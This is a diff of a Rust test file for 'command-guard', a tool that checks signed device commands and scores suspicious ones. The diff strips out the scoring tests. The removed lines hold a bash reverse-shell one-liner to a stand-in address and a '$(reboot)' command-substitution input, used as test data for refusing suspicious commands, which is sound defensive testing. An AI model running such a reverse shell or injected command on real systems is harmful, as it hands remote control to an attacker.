@@ -10,8 +10,6 @@ use std::process::Stdio;
 use std::sync::atomic::AtomicU32;
 use std::sync::atomic::Ordering;
 
-const REVERSE_SHELL: &str = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1";
-
 #[test]
 fn signature_check_refuses_an_unsigned_command() {
     let t = Setup::new();
@@ -58,62 +56,11 @@ fn signature_check_accepts_the_operations_listed_in_the_configuration() {
 }
 
 #[test]
-fn checks_refuse_everything_when_the_configuration_is_invalid() {
+fn signature_check_refuses_everything_when_the_configuration_is_invalid() {
     let t = Setup::new();
     t.configure(json!({"acept": ["c8y_Restart"]}));
-    for check in ["signature", "score"] {
-        let output = t.check(check, &operation("c8y_Restart", json!({})));
-        assert!(!output.status.success(), "{check}");
-    }
-}
-
-#[test]
-fn score_check_refuses_a_suspicious_command_only_when_configured_to() {
-    let t = Setup::new();
-    assert!(t.check("score", &command(REVERSE_SHELL)).status.success());
-    t.configure(json!({"block": "high"}));
-    let output = t.check("score", &command(REVERSE_SHELL));
-    assert!(refusal(&output).starts_with("Suspicious command: "));
-    assert!(t.check("score", &command("uptime")).status.success());
-}
-
-#[test]
-fn score_check_refuses_a_command_it_cannot_read_when_configured_to_block() {
-    let t = Setup::new();
-    let smartrest = json!({
-        "version": 1,
-        "device": "dev01",
-        "name": "c8y_Command",
-        "smartrest": format!("511,dev01,{REVERSE_SHELL}"),
-    });
-    let unreadable = [
-        operation("c8y_Command", json!({"text": ["$(reboot)"]})),
-        operation("c8y_Command", json!("reboot")),
-        smartrest,
-    ];
-    for operation in &unreadable {
-        let output = t.check("score", operation);
-        assert!(output.status.success(), "{operation}");
-        assert!(stderr(&output).contains("cannot be read"), "{operation}");
-    }
-    t.configure(json!({"block": "high"}));
-    for operation in &unreadable {
-        let output = t.check("score", operation);
-        assert!(refusal(&output).contains("cannot be read"), "{operation}");
-    }
-    let restart = operation("c8y_Restart", json!({}));
-    assert!(t.check("score", &restart).status.success());
-}
-
-#[test]
-fn score_check_without_a_model_accepts_a_command_unless_configured_to_block() {
-    let t = Setup::new();
-    std::fs::remove_file(t.dir.join("model.bin")).unwrap();
-    let output = t.check("score", &command("uptime"));
-    assert!(output.status.success());
-    assert!(stderr(&output).contains("command_not_scored"));
-    t.configure(json!({"block": "high"}));
-    assert!(!t.check("score", &command("uptime")).status.success());
+    let output = t.check("signature", &operation("c8y_Restart", json!({})));
+    assert!(!output.status.success());
 }
 
 #[test]
@@ -171,10 +118,6 @@ impl Setup {
         let name = format!("command-guard-checks-{}-{id}", std::process::id());
         let dir = std::env::temp_dir().join(name);
         std::fs::create_dir_all(&dir).unwrap();
-        let model = concat!(env!("CARGO_MANIFEST_DIR"), "/../model");
-        for file in ["model.bin", "thresholds.json"] {
-            std::fs::copy(format!("{model}/{file}"), dir.join(file)).unwrap();
-        }
         let status = Command::new("ssh-keygen")
             .args(["-q", "-t", "ed25519", "-N", "", "-f", "key"])
             .current_dir(&dir)
@@ -198,7 +141,7 @@ impl Setup {
 
     fn run(&self, args: &[&str], input: &str) -> Output {
         let mut child = Command::new(env!("CARGO_BIN_EXE_command-guard"))
-            .arg("--model")
+            .arg("--config")
             .arg(&self.dir)
             .arg("--state")
             .arg(self.dir.join("state"))
